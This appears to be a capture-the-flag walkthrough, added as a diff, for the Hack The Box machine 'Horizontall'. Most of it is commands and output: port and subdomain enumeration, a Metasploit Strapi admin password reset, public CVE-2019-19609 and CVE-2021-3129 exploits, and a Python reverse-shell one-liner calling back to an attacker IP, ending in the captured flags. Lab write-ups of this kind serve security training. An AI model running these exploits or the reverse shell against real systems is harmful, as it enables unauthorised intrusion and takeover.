@@ -1,0 +1,236 @@
+-----------
+Horizontall
+-----------
+
+sudo nmap 10.129.108.114 -p- -sCVS --min-rate 4000
+
+Starting Nmap 7.95 ( https://nmap.org ) at 2026-12-02 07:43 EST
+Nmap scan report for 10.129.108.114
+Host is up (0.0078s latency).
+Not shown: 65533 closed tcp ports (reset)
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 7.6p1 Ubuntu 4ubuntu0.5 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey:
+|   2048 ee:77:41:43:d4:82:bd:3e:6e:6e:50:cd:ff:6b:0d:d5 (RSA)
+|   256 3a:d5:89:d5:da:95:59:d9:df:01:68:37:ca:d5:10:b0 (ECDSA)
+|_  256 4a:00:04:b4:9d:29:e7:af:37:16:1b:4f:80:2d:98:94 (ED25519)
+80/tcp open  http    nginx 1.14.0 (Ubuntu)
+|_http-title: Did not follow redirect to http://horizontall.htb
+|_http-server-header: nginx/1.14.0 (Ubuntu)
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 14.30 seconds
+----------------------------------------------------------------------------------------------------------------------------------------------------
+
+echo 10.129.108.114 horizontall.htb api-prod.horizontall.htb | sudo tee -a /etc/hosts
+----------------------------------------------------------------------------------------------------------------------------------------------------
+
+ffuf -u http://horizontall.htb/   -H 'Host: FUZZ.horizontall.htb' -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-110000.txt -ac -t 20
+
+...
+api-prod                [Status: 200, Size: 413, Words: 76, Lines: 20, Duration: 49ms]
+...
+----------------------------------------------------------------------------------------------------------------------------------------------------
+
+gobuster dir -u http://api-prod.horizontall.htb -w /usr/share/wordlists/dirb/common.txt -x txt,html,zip,php -t 20
+
+...
+/Admin                (Status: 200) [Size: 854]
+/admin                (Status: 200) [Size: 854]
+/ADMIN                (Status: 200) [Size: 854]
+/favicon.ico          (Status: 200) [Size: 1150]
+/index.html           (Status: 200) [Size: 413]
+/index.html           (Status: 200) [Size: 413]
+/robots.txt           (Status: 200) [Size: 121]
+/reviews              (Status: 200) [Size: 507]
+/users                (Status: 403) [Size: 60]
+...
+----------------------------------------------------------------------------------------------------------------------------------------------------
+
+gobuster dir -u http://api-prod.horizontall.htb/reviews -w /usr/share/wordlists/dirb/common.txt -x txt,html,zip,php -t 20
+...
+/01                   (Status: 200) [Size: 149]
+/01.html              (Status: 200) [Size: 149]
+/01.txt               (Status: 200) [Size: 149]
+/01.php               (Status: 200) [Size: 149]
+/01.zip               (Status: 200) [Size: 149]
+/02                   (Status: 200) [Size: 158]
+/02.txt               (Status: 200) [Size: 158]
+/02.php               (Status: 200) [Size: 158]
+/02.html              (Status: 200) [Size: 158]
+/02.zip               (Status: 200) [Size: 158]
+/03                   (Status: 200) [Size: 196]
+/03.txt               (Status: 200) [Size: 196]
+/03.php               (Status: 200) [Size: 196]
+/03.html              (Status: 200) [Size: 196]
+/03.zip               (Status: 200) [Size: 196]
+/1                    (Status: 200) [Size: 149]
+/1.txt                (Status: 200) [Size: 149]
+/1.html               (Status: 200) [Size: 149]
+/1.zip                (Status: 200) [Size: 149]
+/1.php                (Status: 200) [Size: 149]
+/1x1                  (Status: 200) [Size: 149]
+/1x1.zip              (Status: 200) [Size: 149]
+/1x1.txt              (Status: 200) [Size: 149]
+/1x1.php              (Status: 200) [Size: 149]
+/1x1.html             (Status: 200) [Size: 149]
+/2                    (Status: 200) [Size: 158]
+/2.html               (Status: 200) [Size: 158]
+/2.zip                (Status: 200) [Size: 158]
+/2.txt                (Status: 200) [Size: 158]
+/2.php                (Status: 200) [Size: 158]
+/2g                   (Status: 200) [Size: 158]
+/2g.txt               (Status: 200) [Size: 158]
+/2g.html              (Status: 200) [Size: 158]
+/2g.zip               (Status: 200) [Size: 158]
+/2g.php               (Status: 200) [Size: 158]
+/3                    (Status: 200) [Size: 196]
+/3.php                (Status: 200) [Size: 196]
+/3.txt                (Status: 200) [Size: 196]
+/3.zip                (Status: 200) [Size: 196]
+/3.html               (Status: 200) [Size: 196]
+/3g.txt               (Status: 200) [Size: 196]
+/3g                   (Status: 200) [Size: 196]
+/3g.html              (Status: 200) [Size: 196]
+/3g.zip               (Status: 200) [Size: 196]
+/3g.php               (Status: 200) [Size: 196]
+/3rdparty.txt         (Status: 200) [Size: 196]
+/3rdparty.html        (Status: 200) [Size: 196]
+/3rdparty.zip         (Status: 200) [Size: 196]
+/3rdparty             (Status: 200) [Size: 196]
+/3rdparty.php         (Status: 200) [Size: 196]
+/count                (Status: 200) [Size: 1]
+Progress: 23070 / 23075 (99.98%)
+----------------------------------------------------------------------------------------------------------------------------------------------------
+
+curl http://api-prod.horizontall.htb/reviews | jq
+
+  % Total    % Received % Xferd  Average Speed   Time    Time     Time  Current
+                                 Dload  Upload   Total   Spent    Left  Speed
+100   507  100   507    0     0  19814      0 --:--:-- --:--:-- --:--:-- 20280
+[
+  {
+    "id": 1,
+    "name": "wail",
+    "description": "This is good service",
+    "stars": 4,
+    "created_at": "2021-05-29T13:23:38.000Z",
+    "updated_at": "2021-05-29T13:23:38.000Z"
+  },
+  {
+    "id": 2,
+    "name": "doe",
+    "description": "i'm satisfied with the product",
+    "stars": 5,
+    "created_at": "2021-05-29T13:24:17.000Z",
+    "updated_at": "2021-05-29T13:24:17.000Z"
+  },
+  {
+    "id": 3,
+    "name": "john",
+    "description": "create service with minimum price i hop i can buy more in the futur",
+    "stars": 5,
+    "created_at": "2021-05-29T13:25:26.000Z",
+    "updated_at": "2021-05-29T13:25:26.000Z"
+  }
+]
+----------------------------------------------------------------------------------------------------------------------------------------------------
+
+msfconsole -q
+[msf](Jobs:0 Agents:0) >> search strapi
+
+Matching Modules
+================
+
+   #  Name                                            Disclosure Date  Rank    Check  Description
+   -  ----                                            ---------------  ----    -----  -----------
+   0  auxiliary/scanner/http/strapi_3_password_reset  2022-02-09       normal  No     Strapi CMS Unauthenticated Password Reset
+
+
+Interact with a module by name or index. For example info 0, use 0 or use auxiliary/scanner/http/strapi_3_password_reset
+---
+
+[msf](Jobs:0 Agents:0) >> use 0
+---
+
+[msf](Jobs:0 Agents:0) auxiliary(scanner/http/strapi_3_password_reset) >> show options
+
+Module options (auxiliary/scanner/http/strapi_3_password_reset):
+
+   Name          Current Setting  Required  Description
+   ----          ---------------  --------  -----------
+   NEW_PASSWORD                   yes       New Admin password
+   Proxies                        no        A proxy chain of format type:host:port[,type:host:port][...]. Supported proxies: sapni, socks4, http, socks5, socks5h
+   RHOSTS                         yes       The target host(s), see https://docs.metasploit.com/docs/using-metasploit/basics/using-metasploit.html
+   RPORT         80               yes       The target port (TCP)
+   SSL           false            no        Negotiate SSL/TLS for outgoing connections
+   TARGETURI     /                yes       The base path to strapi
+   THREADS       1                yes       The number of concurrent threads (max one per host)
+   VHOST                          no        HTTP server virtual host
+
+
+View the full module info with the info, or info -d command.
+---
+
+[msf](Jobs:0 Agents:0) auxiliary(scanner/http/strapi_3_password_reset) >> set NEW_PASSWORD password
+NEW_PASSWORD => password
+---
+
+[msf](Jobs:0 Agents:0) auxiliary(scanner/http/strapi_3_password_reset) >> set RHOSTS api-prod.horizontall.htb
+RHOSTS => api-prod.horizontall.htb
+---
+
+[msf](Jobs:0 Agents:0) auxiliary(scanner/http/strapi_3_password_reset) >> run
+[*] Resetting admin password...
+[+] Password changed successfully!
+[+] User: admin
+[+] Email: admin@horizontall.htb
+[+] PASSWORD: password
+[*] Auxiliary module execution completed
+----------------------------------------------------------------------------------------------------------------------------------------------------
+
+nc -lvnp 6666
+---
+
+git clone https://github.com/glowbase/CVE-2019-19609.git
+---
+
+cd CVE-2019-19609/
+---
+
+python3 exploit.py http://api-prod.horizontall.htb 10.10.14.39 6666
+---
+
+Listening on 0.0.0.0 6666
+Connection received on 10.129.108.114 46702
+$ id
+uid=1001(strapi) gid=1001(strapi) groups=1001(strapi)
+---
+
+$ cat /home/developer/user.txt
+091ebd724ef642fab7a7ec434544277d
+----------------------------------------------------------------------------------------------------------------------------------------------------
+
+cat /etc/passwd
+
+root:x:0:0:root:/root:/bin/bash
+...
+developer:x:1000:1000:hackthebox:/home/developer:/bin/bash
+...
+----
+
+git clone https://github.com/nth347/CVE-2021-3129_exploit.git
+---
+
+nc -lvnp 7878
+---
+
+./exploit.py http://localhost:8000 Monolog/RCE1 "python -c 'socket=__import__("socket");os=__import__("os");pty=__import__("pty");s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.10.14.39",7878));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);pty.spawn("/bin/sh")'"
+---
+
+Listening on 0.0.0.0 7878
+
+# cat /root/root.txt
+a89fa0246583e60349997cee86faafc9
+----------------------------------------------------------------------------------------------------------------------------------------------------
